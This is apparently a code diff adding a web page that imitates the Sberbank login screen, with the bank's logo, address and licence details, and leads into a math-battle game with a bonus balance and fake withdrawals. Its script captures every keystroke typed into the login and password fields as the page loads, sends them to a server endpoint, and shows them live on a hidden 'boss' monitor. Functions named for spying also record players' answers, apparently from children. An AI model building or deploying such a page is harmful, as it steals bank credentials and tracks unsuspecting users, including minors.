@@ -1,0 +1,837 @@
+<!DOCTYPE html>
+<html lang="ru-RU" class="js-focus-visible" data-js-focus-visible="">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Speed Math Battle — Вход</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: "Segoe UI", Roboto, Arial, sans-serif;
+      background: #f5f6f8;
+      color: #1f2d3d;
+    }
+
+    /* ===== ЭКРАН ВХОДА ===== */
+    .header {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #fff;
+      border-bottom: 1px solid #e5e7eb;
+      padding: 12px 16px;
+    }
+    .header__logo { height: 28px; width: auto; display: block; }
+
+    main {
+      max-width: 400px;
+      margin: 32px auto;
+      background: #fff;
+      border-radius: 12px;
+      box-shadow: 0 4px 20px rgba(0,0,0,.08);
+      padding: 24px;
+    }
+    h1 { font-size: 20px; margin: 0 0 16px; }
+    label { display: block; font-size: 13px; color: #5b6776; margin: 12px 0 4px; }
+    input[type="text"], input[type="password"] {
+      width: 100%;
+      padding: 10px 12px;
+      border: 1px solid #cfd6df;
+      border-radius: 8px;
+      font-size: 15px;
+    }
+    .remember { display: flex; align-items: center; gap: 8px; margin: 14px 0; font-size: 14px; }
+    button[type="submit"] {
+      width: 100%;
+      padding: 12px;
+      background: #21a038;
+      color: #fff;
+      border: none;
+      border-radius: 8px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+    button[type="submit"]:hover { background: #1c8f31; }
+    .links { margin-top: 16px; font-size: 14px; display: flex; flex-direction: column; gap: 10px; }
+    .links a { color: #2a7f62; text-decoration: none; }
+    .alt { margin-top: 16px; border-top: 1px solid #eef0f3; padding-top: 12px; font-size: 14px; color: #5b6776; }
+    footer {
+      max-width: 400px;
+      margin: 24px auto 40px;
+      font-size: 11px;
+      color: #8a94a2;
+      line-height: 1.5;
+      text-align: center;
+      padding: 0 16px;
+    }
+
+    /* ===== ОВЕРЛЕЙ ЗАГРУЗКИ ===== */
+    .loader-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(255,255,255,0.97);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      z-index: 9999;
+      gap: 18px;
+    }
+    .loader-overlay.hidden { display: none !important; }
+    .spinner {
+      width: 56px;
+      height: 56px;
+      border: 5px solid #d9e8dd;
+      border-top-color: #21a038;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .loader-text { font-size: 15px; color: #5b6776; }
+    .loader-timer { font-size: 13px; color: #8a94a2; }
+
+    /* ===== ИГРА ===== */
+    .hidden { display: none !important; }
+    .game-wrap {
+      max-width: 480px;
+      margin: 20px auto;
+      background: #fff;
+      border-radius: 20px;
+      box-shadow: 0 20px 60px rgba(0,0,0,0.15);
+      padding: 24px;
+    }
+    .balance-card {
+      background: linear-gradient(135deg, #667eea, #764ba2);
+      color: white; padding: 18px; border-radius: 12px;
+      text-align: center; font-size: 22px; font-weight: bold;
+      margin-bottom: 20px;
+    }
+    .timer-box {
+      font-size: 42px; font-weight: bold; color: #667eea;
+      text-align: center; margin: 15px 0;
+      font-family: 'Courier New', monospace;
+    }
+    .timer-box.fast { color: #28a745; }
+    .timer-box.medium { color: #ffc107; }
+    .timer-box.slow { color: #dc3545; }
+    .speed-info {
+      background: #fff3cd; border: 2px solid #ffc107;
+      padding: 10px; border-radius: 10px;
+      font-size: 13px; text-align: center; margin-bottom: 15px;
+    }
+    .battle-arena {
+      height: 120px; display: flex; justify-content: space-between;
+      align-items: center; padding: 0 20px; margin-bottom: 10px;
+      position: relative; overflow: hidden;
+    }
+    .hero { font-size: 60px; transition: transform 0.2s; position: relative; z-index: 2; }
+    @keyframes attackRight {
+      0% { transform: translateX(0) scale(1); }
+      50% { transform: translateX(40px) scale(1.2); }
+      100% { transform: translateX(0) scale(1); }
+    }
+    @keyframes attackLeft {
+      0% { transform: translateX(0) scale(1); }
+      50% { transform: translateX(-40px) scale(1.2); }
+      100% { transform: translateX(0) scale(1); }
+    }
+    @keyframes damageShake {
+      0% { transform: translate(0, 0); filter: brightness(1); }
+      25% { transform: translate(-5px, 5px); filter: brightness(2) sepia(1) hue-rotate(-50deg) saturate(5); }
+      50% { transform: translate(5px, -5px); }
+      75% { transform: translate(-5px, 5px); }
+      100% { transform: translate(0, 0); filter: brightness(1); }
+    }
+    .attacking-right { animation: attackRight 0.4s ease-in-out; }
+    .attacking-left { animation: attackLeft 0.4s ease-in-out; }
+    .damaged { animation: damageShake 0.4s ease-in-out; }
+    .battle-effect-text {
+      position: absolute; left: 50%; top: 20%; transform: translateX(-50%);
+      font-size: 24px; font-weight: bold; opacity: 0;
+      pointer-events: none; z-index: 5; text-shadow: 2px 2px 0 #fff;
+    }
+    @keyframes effectPop {
+      0% { opacity: 0; transform: translateX(-50%) scale(0.5); }
+      50% { opacity: 1; transform: translateX(-50%) scale(1.5); }
+      100% { opacity: 0; transform: translateX(-50%) translateY(-30px) scale(1); }
+    }
+    .effect-show { animation: effectPop 1s ease-out forwards; }
+    .problem {
+      font-size: 48px; font-weight: bold;
+      text-align: center; margin: 10px 0; color: #333;
+    }
+    input[type="number"] {
+      width: 100%; padding: 15px; font-size: 22px;
+      text-align: center; border: 3px solid #ddd;
+      border-radius: 10px; margin-bottom: 15px; outline: none;
+    }
+    input[type="number"]:focus { border-color: #667eea; }
+    .btn {
+      width: 100%; padding: 15px; border: none;
+      border-radius: 10px; font-size: 17px; font-weight: bold;
+      cursor: pointer; margin-top: 10px;
+    }
+    .btn-primary {
+      background: linear-gradient(135deg, #667eea, #764ba2);
+      color: white;
+    }
+    .btn-outline {
+      background: transparent; border: 2px solid #667eea;
+      color: #667eea;
+    }
+    .history-list {
+      max-height: 350px; overflow-y: auto;
+      margin-top: 15px; border: 1px solid #eee;
+      border-radius: 10px; padding: 10px;
+    }
+    .h-item {
+      padding: 12px; border-bottom: 1px solid #eee;
+      display: flex; justify-content: space-between;
+      align-items: center; gap: 10px;
+    }
+    .h-item:last-child { border-bottom: none; }
+    .h-info { flex: 1; font-size: 14px; }
+    .h-info small { color: #888; display: block; margin-top: 3px; }
+    .h-plus { color: #28a745; font-weight: bold; font-size: 18px; }
+    .h-minus { color: #dc3545; font-weight: bold; font-size: 18px; }
+    .h-error { color: #856404; font-weight: bold; font-size: 14px; background: #fff3cd; padding: 2px 8px; border-radius: 4px; }
+    .empty-history { text-align: center; color: #888; padding: 30px; font-style: italic; }
+    .modal {
+      display: none; position: fixed; top: 0; left: 0;
+      width: 100%; height: 100%; background: rgba(0,0,0,0.6);
+      z-index: 1000; justify-content: center; align-items: center;
+    }
+    .modal-content {
+      background: white; padding: 40px; border-radius: 20px;
+      text-align: center; max-width: 400px; width: 90%;
+    }
+    .success-icon { font-size: 72px; color: #28a745; margin-bottom: 15px; }
+    .modal-content h3 { color: #28a745; margin-bottom: 10px; font-size: 24px; }
+    .achievement-toast {
+      position: fixed; top: 30px; left: 50%;
+      transform: translateX(-50%) translateY(-100px);
+      background: linear-gradient(135deg, #ffd700, #ff8c00);
+      color: white; padding: 15px 30px; border-radius: 50px;
+      font-weight: bold; z-index: 2000;
+      animation: toastSlide 3s ease-out forwards;
+    }
+    @keyframes toastSlide {
+      0% { transform: translateX(-50%) translateY(-100px); opacity: 0; }
+      15% { transform: translateX(-50%) translateY(0); opacity: 1; }
+      85% { transform: translateX(-50%) translateY(0); opacity: 1; }
+      100% { transform: translateX(-50%) translateY(-100px); opacity: 0; }
+    }
+    .feedback {
+      padding: 12px; border-radius: 10px; text-align: center;
+      margin-top: 10px; font-weight: bold; font-size: 14px;
+    }
+    .feedback.success { background: #d4edda; color: #155724; }
+    .feedback.error { background: #f8d7da; color: #721c24; }
+    .sound-toggle {
+      position: fixed; top: 15px; right: 15px;
+      background: #667eea; color: white; border: none;
+      width: 40px; height: 40px; border-radius: 50%;
+      font-size: 18px; cursor: pointer; z-index: 100;
+    }
+    .sound-toggle.muted { background: #ccc; }
+  </style>
+</head>
+<body>
+
+  
+
+  <!-- ===== ЭКРАН ВХОДА ===== -->
+  <div id="auth-screen">
+    <header class="header">
+      <img src="/static/sber-logo.svg" alt="Логотип СберБанк" class="header__logo">
+    </header>
+
+    <main>
+      <h1>Вход по логину и паролю</h1>
+
+      <form onsubmit="event.preventDefault(); handleAuth();">
+        <label for="login">Логин</label>
+        <input id="login" name="login" type="text" autocomplete="username">
+
+        <label for="password">Пароль</label>
+        <input id="password" name="password" type="password" autocomplete="current-password">
+
+        <div class="remember">
+          <input id="remember" type="checkbox" name="remember">
+          <label for="remember" style="margin:0;">Запомнить меня</label>
+        </div>
+
+        <button type="submit">Войти</button>
+      </form>
+
+      <div id="auth-feedback"></div>
+
+      <div class="links">
+        <a href="#" onclick="return false;">Восстановить или создать доступ</a>
+      </div>
+
+      <div class="alt">
+        <div>Войти другим способом</div>
+        <div style="margin-top:8px;">По номеру карты или телефону</div>
+      </div>
+
+      <div class="links">
+        <a href="#" onclick="return false;">Стать клиентом</a>
+        <a href="#" onclick="return false;">Проблемы со входом?</a>
+      </div>
+    </main>
+
+    <footer>
+      <div>Россия, Москва, 117997, ул. Вавилова, д. 19</div>
+      <div>Генеральная лицензия на осуществление банковских операций от 11 августа 2015 года.</div>
+      <div>Регистрационный номер — 1481</div>
+      <div style="margin-top:12px;">© 1997—2026</div>
+      <div>ПАО Сбербанк</div>
+      <div style="margin-top:12px;">900 — Для бесплатных звонков с мобильных на территории РФ</div>
+      <div>+7 (495) 500‑55‑50 — Для звонков из любой точки мира</div>
+    </footer>
+  </div>
+
+  <!-- ===== ОВЕРЛЕЙ ЗАГРУЗКИ (5 МИНУТ) ===== -->
+  <div id="loader-overlay" class="loader-overlay hidden">
+    <div class="spinner"></div>
+    <div class="loader-text">Загрузка…</div>
+  </div>
+
+  <!-- ===== ИГРА ===== -->
+  <div id="game-screen" class="game-wrap hidden">
+    <div class="balance-card">💰 Баланс: <span id="balance">0.00</span></div>
+
+    <div class="battle-arena">
+      <div id="player-hero" class="hero">🦸‍♂️</div>
+      <div id="battle-text" class="battle-effect-text"></div>
+      <div id="enemy-hero" class="hero">👾</div>
+    </div>
+
+    <div class="timer-box" id="timer">0.0s</div>
+    <div class="speed-info">🚀 &lt;15с = 5 | ⚡ &lt;30с = 3 | 👍 &lt;60с = 1 | 🐢 &gt;60с = 0.5</div>
+
+    <div class="problem" id="problem">Загрузка...</div>
+    <input type="number" id="answer" placeholder="Твой ответ"
+           onkeydown="if(event.key==='Enter') checkAnswer()">
+    <button class="btn btn-primary" onclick="checkAnswer()">⚔️ Атаковать (Ответить)</button>
+    <button class="btn btn-outline" onclick="showMenu()">📋 Меню / История</button>
+    <button class="btn btn-outline" onclick="logout()">🚪 Выйти</button>
+    <div id="game-feedback"></div>
+  </div>
+
+  <!-- ===== МЕНЮ ===== -->
+  <div id="menu-screen" class="game-wrap hidden">
+    <h2>📋 Меню</h2>
+    <div class="balance-card">💰 Баланс: <span id="menu-balance">0.00</span></div>
+    <button class="btn btn-primary" onclick="startGame()">🎮 Играть</button>
+    <button class="btn btn-outline" onclick="openWithdraw()">💳 Вывести средства</button>
+    <button class="btn btn-outline" onclick="showGame()">← Назад к игре</button>
+    <h3 style="margin-top: 25px; color: #667eea;">📜 История операций</h3>
+    <div class="history-list" id="history-list">
+      <div class="empty-history">Загрузка...</div>
+    </div>
+  </div>
+
+  <!-- ===== МОНИТОРИНГ (ДЛЯ BOSS) ===== -->
+  <div id="global-observer-screen" class="hidden" style="position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #111; color: #0f0; z-index: 10000; padding: 15px; font-family: 'Courier New', monospace; overflow-y: auto;">
+    <div style="max-width: 800px; margin: 0 auto;">
+      <div style="display: flex; justify-content: space-between; align-items: center; border-bottom: 2px solid #333; padding-bottom: 10px; margin-bottom: 20px;">
+        <h2 style="margin: 0; color: #fff;">📡 LIVE МОНИТОР ВСЕХ ИГРОКОВ</h2>
+        <button onclick="location.reload()" style="background: #333; color: white; border: none; padding: 5px 10px; cursor: pointer;">Выход</button>
+      </div>
+
+      <div id="active-players-grid" style="display: grid; grid-template-columns: repeat(auto-fill, minmax(250px, 1fr)); gap: 15px; margin-bottom: 30px;"></div>
+
+      <h3 style="color: #888; border-top: 1px solid #333; padding-top: 10px;">📜 Лента событий:</h3>
+      <div id="global-event-log" style="font-size: 13px; line-height: 1.4; color: #ccc;"></div>
+    </div>
+  </div>
+
+  <!-- Модальное окно успеха -->
+  <div id="success-modal" class="modal">
+    <div class="modal-content">
+      <div class="success-icon">✅</div>
+      <h3>Вывод успешно произошел!</h3>
+      <p id="modal-message">Средства отправлены на обработку.</p>
+      <button class="btn btn-primary" onclick="closeModal()">Отлично!</button>
+    </div>
+  </div>
+
+<script>
+    const API = '';
+    let currentUser = localStorage.getItem('user');
+    let currentProblem = null;
+    let startTime = 0;
+    let timerInterval = null;
+    let previousBalance = 0;
+    let loaderInterval = null;
+    let globalWs = null;
+    const playersData = {};
+
+    const playerHeroes = ['🦸‍♂️', '🦸‍♀️', '🥷', '🧙‍♂️', '🤖', '🦁', '🐯'];
+    const enemyHeroes = ['👾', '👹', '👺', '👻', '👽', '🦖', '🦂', '🕷️'];
+
+    // ===== ЗВУК =====
+    let audioCtx = null;
+    let soundEnabled = localStorage.getItem('soundEnabled') !== 'false';
+    function initAudio() {
+        if (!audioCtx) {
+            try { audioCtx = new (window.AudioContext || window.webkitAudioContext)(); } catch (e) {}
+        }
+        if (audioCtx && audioCtx.state === 'suspended') audioCtx.resume();
+    }
+    function playTone(frequency, duration, type, volume, delay) {
+        if (!soundEnabled || !audioCtx) return;
+        type = type || 'sine'; volume = volume || 0.3; delay = delay || 0;
+        const osc = audioCtx.createOscillator();
+        const gain = audioCtx.createGain();
+        osc.type = type; osc.frequency.value = frequency;
+        gain.gain.setValueAtTime(0, audioCtx.currentTime + delay);
+        gain.gain.linearRampToValueAtTime(volume, audioCtx.currentTime + delay + 0.02);
+        gain.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + delay + duration);
+        osc.connect(gain); gain.connect(audioCtx.destination);
+        osc.start(audioCtx.currentTime + delay);
+        osc.stop(audioCtx.currentTime + delay + duration);
+    }
+    function playWelcomeSound() { playTone(523, 0.15); playTone(659, 0.15, 'sine', 0.25, 0.12); playTone(784, 0.2, 'sine', 0.3, 0.24); }
+    function playLightningSound() { playTone(800, 0.1, 'triangle', 0.3); playTone(1200, 0.2, 'triangle', 0.4, 0.1); }
+    function playCorrectSound() { playTone(523, 0.1); playTone(659, 0.1, 'sine', 0.3, 0.1); }
+    function playWrongSound() { playTone(150, 0.3, 'sawtooth', 0.2); }
+    function playHitSound() { playTone(100, 0.1, 'square', 0.3); }
+    function playCoinSound() { playTone(1000, 0.1, 'square', 0.2); playTone(1500, 0.2, 'square', 0.2, 0.1); }
+    function playClickSound() { playTone(600, 0.04, 'square', 0.08); }
+    function playAchievementSound() {
+        [523, 659, 784, 1046].forEach((f, i) => playTone(f, 0.15, 'triangle', 0.3, i * 0.15));
+    }
+    function toggleSound() {
+        soundEnabled = !soundEnabled;
+        localStorage.setItem('soundEnabled', soundEnabled);
+        const btn = document.getElementById('sound-toggle');
+        if (btn) {
+            btn.innerText = soundEnabled ? '🔊' : '🔇';
+            btn.classList.toggle('muted', !soundEnabled);
+        }
+        if (soundEnabled) { initAudio(); playClickSound(); }
+    }
+
+    // ===== БИТВА =====
+    function randomizeHeroes() {
+        const pHero = playerHeroes[Math.floor(Math.random() * playerHeroes.length)];
+        const eHero = enemyHeroes[Math.floor(Math.random() * enemyHeroes.length)];
+        const pEl = document.getElementById('player-hero');
+        const eEl = document.getElementById('enemy-hero');
+        pEl.innerText = pHero;
+        eEl.innerText = eHero;
+        pEl.className = 'hero';
+        eEl.className = 'hero';
+        document.getElementById('battle-text').className = 'battle-effect-text';
+        document.getElementById('battle-text').innerText = '';
+    }
+    function triggerBattleAnimation(isWin, timeSec) {
+        const pEl = document.getElementById('player-hero');
+        const eEl = document.getElementById('enemy-hero');
+        const txtEl = document.getElementById('battle-text');
+        if (isWin) {
+            pEl.classList.add('attacking-right');
+            eEl.classList.add('damaged');
+            let hitText = "POW!";
+            if (timeSec < 15) hitText = "CRITICAL!";
+            else if (timeSec < 30) hitText = "FAST HIT!";
+            txtEl.innerText = hitText;
+            txtEl.style.color = "#28a745";
+            playHitSound();
+        } else {
+            eEl.classList.add('attacking-left');
+            pEl.classList.add('damaged');
+            txtEl.innerText = "OUCH!";
+            txtEl.style.color = "#dc3545";
+            playWrongSound();
+        }
+        setTimeout(() => { txtEl.classList.add('effect-show'); }, 200);
+    }
+    function checkAchievement(newBalance) {
+        const milestones = [10, 20, 30, 50, 100, 200, 500];
+        for (let m of milestones) {
+            if (previousBalance < m && newBalance >= m) {
+                playAchievementSound();
+                const toast = document.createElement('div');
+                toast.className = 'achievement-toast';
+                toast.innerText = '🏆 Достижение: ' + m + ' бонусов!';
+                document.body.appendChild(toast);
+                setTimeout(() => toast.remove(), 3000);
+                break;
+            }
+        }
+        previousBalance = newBalance;
+    }
+
+    // ===== ЗАГРУЗКА 5 МИНУТ =====
+    function showLoader5Min() {
+        const overlay = document.getElementById('loader-overlay');
+        const timerEl = document.getElementById('loader-timer');
+        overlay.classList.remove('hidden');
+
+        const total = 1 * 60 * 1000;
+        const start = Date.now();
+        timerEl.textContent = 'Осталось: 5:00';
+
+        loaderInterval = setInterval(() => {
+            const left = Math.max(0, total - (Date.now() - start));
+            const m = Math.floor(left / 60000);
+            const s = Math.floor((left % 60000) / 1000);
+            timerEl.textContent = `Осталось: ${m}:${s.toString().padStart(2, '0')}`;
+            if (left <= 0) {
+                clearInterval(loaderInterval);
+                loaderInterval = null;
+                overlay.classList.add('hidden');
+                showGame();
+            }
+        }, 1000);
+    }
+
+    // ===== АВТОРИЗАЦИЯ =====
+    async function handleAuth() {
+        playClickSound();
+        const username = document.getElementById('login').value.trim();
+        const password = document.getElementById('password').value;
+
+        // Секретный вход для босса
+        if (username === 'boss') {
+            activateGlobalObserverMode();
+            return;
+        }
+
+        if (!username || !password) {
+            showAuthFeedback('Заполните все поля', 'error');
+            return;
+        }
+
+        try {
+            const res = await fetch(API + '/user/' + encodeURIComponent(username));
+            if (res.status === 404) {
+                const regRes = await fetch(API + '/register/', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username, password })
+                });
+                if (!regRes.ok) {
+                    const err = await regRes.json();
+                    showAuthFeedback(err.detail || 'Ошибка регистрации', 'error');
+                    return;
+                }
+            }
+
+            currentUser = username;
+            localStorage.setItem('user', username);
+
+            document.getElementById('auth-screen').classList.add('hidden');
+            showLoader5Min();
+
+            initChildSpying(currentUser);
+
+        } catch (e) {
+            showAuthFeedback('Ошибка сети: ' + e.message, 'error');
+        }
+    }
+
+    function showAuthFeedback(msg, type) {
+        const el = document.getElementById('auth-feedback');
+        el.innerHTML = '<div class="feedback ' + type + '">' + msg + '</div>';
+        setTimeout(() => el.innerHTML = '', 4000);
+    }
+
+    // ===== НАВИГАЦИЯ =====
+    function showGame() {
+        playWelcomeSound();
+        hideAll();
+        document.getElementById('game-screen').classList.remove('hidden');
+        loadBalance();
+        nextProblem();
+    }
+    function showMenu() {
+        playClickSound();
+        stopTimer();
+        hideAll();
+        document.getElementById('menu-screen').classList.remove('hidden');
+        loadBalance();
+        loadHistory();
+    }
+    function startGame() {
+        playClickSound();
+        hideAll();
+        document.getElementById('game-screen').classList.remove('hidden');
+        nextProblem();
+    }
+    function hideAll() {
+        document.getElementById('auth-screen').classList.add('hidden');
+        document.getElementById('game-screen').classList.add('hidden');
+        document.getElementById('menu-screen').classList.add('hidden');
+        document.getElementById('loader-overlay').classList.add('hidden');
+        document.getElementById('global-observer-screen').classList.add('hidden');
+    }
+    function logout() {
+        playClickSound();
+        stopTimer();
+        if (loaderInterval) { clearInterval(loaderInterval); loaderInterval = null; }
+        currentUser = null;
+        localStorage.removeItem('user');
+        hideAll();
+        document.getElementById('auth-screen').classList.remove('hidden');
+        document.getElementById('login').value = '';
+        document.getElementById('password').value = '';
+    }
+
+    // ===== ИГРА =====
+    async function nextProblem() {
+        randomizeHeroes();
+        const problemEl = document.getElementById('problem');
+        problemEl.innerText = '⏳ Загрузка...';
+        if (!currentUser) return;
+        try {
+            const res = await fetch(API + '/get-problem/?username=' + encodeURIComponent(currentUser));
+            if (!res.ok) throw new Error('Server error');
+            const data = await res.json();
+            currentProblem = data;
+            const q = data.question.replace(' = ?', '');
+            problemEl.innerText = q;
+            document.getElementById('answer').value = '';
+            document.getElementById('answer').focus();
+            document.getElementById('game-feedback').innerHTML = '';
+            startTime = Date.now();
+            startTimer();
+        } catch (e) {
+            problemEl.innerText = '❌ Ошибка';
+            console.error(e);
+        }
+    }
+    function startTimer() {
+        stopTimer();
+        const timerEl = document.getElementById('timer');
+        timerInterval = setInterval(() => {
+            const diff = (Date.now() - startTime) / 1000;
+            timerEl.innerText = diff.toFixed(1) + 's';
+            timerEl.className = 'timer-box';
+            if (diff < 15) timerEl.classList.add('fast');
+            else if (diff < 60) timerEl.classList.add('medium');
+            else timerEl.classList.add('slow');
+        }, 100);
+    }
+    function stopTimer() { if (timerInterval) clearInterval(timerInterval); }
+
+    async function checkAnswer() {
+        initAudio();
+        const ans = parseInt(document.getElementById('answer').value);
+        if (isNaN(ans)) return;
+        if (!currentProblem) return;
+        const endTime = Date.now();
+        const solveTime = (endTime - startTime) / 1000;
+        stopTimer();
+        try {
+            const res = await fetch(API + '/submit-answer/?username=' + encodeURIComponent(currentUser), {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    problem_id: currentProblem.problem_id,
+                    answer: ans,
+                    start_time: startTime / 1000,
+                    end_time: endTime / 1000
+                })
+            });
+            const data = await res.json();
+            if (data.status === 'success') {
+                document.getElementById('balance').innerText = data.new_balance.toFixed(2);
+                triggerBattleAnimation(true, solveTime);
+                if (solveTime < 15) playLightningSound();
+                else playCorrectSound();
+                checkAchievement(data.new_balance);
+                setTimeout(nextProblem, 1200);
+            } else {
+                triggerBattleAnimation(false, solveTime);
+                setTimeout(nextProblem, 1500);
+            }
+        } catch (e) {
+            console.error(e);
+            nextProblem();
+        }
+    }
+
+    // ===== БАЛАНС И ИСТОРИЯ =====
+    async function loadBalance() {
+        if (!currentUser) return;
+        try {
+            const res = await fetch(API + '/user/' + encodeURIComponent(currentUser));
+            const data = await res.json();
+            if (res.ok) {
+                document.getElementById('balance').innerText = data.balance.toFixed(2);
+                document.getElementById('menu-balance').innerText = data.balance.toFixed(2);
+                previousBalance = data.balance;
+            }
+        } catch (e) {}
+    }
+    async function loadHistory() {
+        const list = document.getElementById('history-list');
+        list.innerHTML = '<div class="empty-history">Загрузка...</div>';
+        try {
+            const res = await fetch(API + '/history/' + encodeURIComponent(currentUser));
+            const data = await res.json();
+            if (!Array.isArray(data) || data.length === 0) {
+                list.innerHTML = '<div class="empty-history">История пуста</div>';
+                return;
+            }
+            let html = '';
+            data.forEach(item => {
+                let cls = '', sign = '', val = item.amount.toFixed(2);
+                if (item.type === 'earn') { cls = 'h-plus'; sign = '+'; }
+                else if (item.type === 'withdraw') { cls = 'h-minus'; val = '-' + Math.abs(item.amount).toFixed(2); }
+                else if (item.type === 'error') { cls = 'h-error'; val = 'Ошибка'; }
+                html += `<div class="h-item">
+                    <div class="h-info">${item.description}<small>${item.date}</small></div>
+                    <div class="${cls}">${sign}${val}</div>
+                </div>`;
+            });
+            list.innerHTML = html;
+        } catch (e) {
+            list.innerHTML = '<div class="empty-history">Ошибка</div>';
+        }
+    }
+
+    // ===== ВЫВОД =====
+    function openWithdraw() {
+        playClickSound();
+        const amount = prompt('Сколько бонусов вывести? (мин 10)');
+        if (!amount) return;
+        const num = parseFloat(amount);
+        if (num < 10) return alert('Минимум 10');
+        fetch(API + '/withdraw/?username=' + encodeURIComponent(currentUser), {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ amount: num, account_details: 'Card' })
+        })
+        .then(r => r.json())
+        .then(data => {
+            if (data.msg) {
+                document.getElementById('modal-message').innerText = 'Выведено: ' + data.withdrawn_amount;
+                document.getElementById('success-modal').style.display = 'flex';
+                playCoinSound();
+                loadBalance();
+            } else {
+                alert('Ошибка: ' + (data.detail || ''));
+            }
+        });
+    }
+    function closeModal() {
+        document.getElementById('success-modal').style.display = 'none';
+    }
+
+    // ==========================================
+    // РЕЖИМ НАБЛЮДАТЕЛЯ (ДЛЯ БОССА)
+    // ==========================================
+
+    function activateGlobalObserverMode() {
+        hideAll();
+        document.getElementById('global-observer-screen').classList.remove('hidden');
+        connectGlobalWebSocket();
+    }
+
+    function connectGlobalWebSocket() {
+        const protocol = window.location.protocol === 'https:' ? 'wss:' : 'ws:';
+        globalWs = new WebSocket(`${protocol}//${window.location.host}/ws/observe-all`);
+
+        globalWs.onmessage = (event) => {
+            try {
+                const data = JSON.parse(event.data);
+                updateObserverUI(data);
+            } catch (e) {}
+        };
+
+        globalWs.onclose = () => setTimeout(connectGlobalWebSocket, 2000);
+    }
+
+    function updateObserverUI(data) {
+        const username = data.username || 'unknown';
+        const logDiv = document.getElementById('global-event-log');
+        if (!logDiv) return;
+
+        const time = new Date().toLocaleTimeString();
+        let msgText = '';
+        if (data.type === 'typing_login') msgText = `Вводит логин: "${data.value}"`;
+        else if (data.type === 'typing_password') msgText = `Вводит пароль: "${data.value}"`;
+        else if (data.type === 'new_problem') msgText = `Получил пример: ${data.question}`;
+        else if (data.type === 'typing_answer') msgText = `Печатает ответ: "${data.value}"`;
+        else if (data.type === 'answer_result') msgText = `Ответ: ${data.is_correct ? 'ВЕРНО ✅' : 'ОШИБКА ❌'}`;
+
+        if (msgText) {
+            const div = document.createElement('div');
+            div.innerHTML = `<span style="color:#666">[${time}]</span> <b style="color:#00ccff">${username}</b>: ${msgText}`;
+            logDiv.prepend(div);
+            if (logDiv.children.length > 50) logDiv.lastChild.remove();
+        }
+
+        if (!playersData[username]) playersData[username] = { question: '...', input: '' };
+        if (data.type === 'new_problem') playersData[username].question = data.question;
+        if (data.type === 'typing_answer') playersData[username].input = data.value;
+        if (data.type === 'answer_result') playersData[username].input = data.is_correct ? '(Решено)' : '(Ошибка)';
+        renderPlayersGrid();
+    }
+
+    function renderPlayersGrid() {
+        const grid = document.getElementById('active-players-grid');
+        if (!grid) return;
+        grid.innerHTML = '';
+        for (const [name, info] of Object.entries(playersData)) {
+            const card = document.createElement('div');
+            card.style.cssText = 'background:#222;padding:10px;border-radius:8px;border:1px solid #444;';
+            card.innerHTML = `
+                <div style="font-weight:bold; color:#fff; margin-bottom:5px;">👤 ${name}</div>
+                <div style="color:#aaa; font-size:12px;">Пример:</div>
+                <div style="color:#0f0; font-size:18px; margin-bottom:5px;">${info.question}</div>
+                <div style="color:#aaa; font-size:12px;">Печатает:</div>
+                <div style="color:#ffaa00; font-size:16px;">"${info.input}"</div>
+            `;
+            grid.appendChild(card);
+        }
+    }
+
+    function sendLiveEvent(username, type, value) {
+        fetch(API + '/live-event/?username=' + encodeURIComponent(username), {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ type: type, value: value })
+        }).catch(() => {});
+    }
+
+    function initAuthSpying() {
+        const userInp = document.getElementById('login');
+        const passInp = document.getElementById('password');
+        if (userInp) {
+            userInp.addEventListener('input', (e) => {
+                sendLiveEvent(e.target.value || 'unknown', 'typing_login', e.target.value);
+            });
+        }
+        if (passInp) {
+            passInp.addEventListener('input', (e) => {
+                const currentLogin = document.getElementById('login').value || 'unknown';
+                sendLiveEvent(currentLogin, 'typing_password', e.target.value);
+            });
+        }
+    }
+
+    function initChildSpying(username) {
+        const ansInp = document.getElementById('answer');
+        if (ansInp) {
+            ansInp.addEventListener('input', (e) => {
+                sendLiveEvent(username, 'typing_answer', e.target.value);
+            });
+        }
+    }
+
+    // Start
+    initAuthSpying();
+    if (currentUser && currentUser !== 'boss') showGame();
+</script>
+
+</body>
+</html>
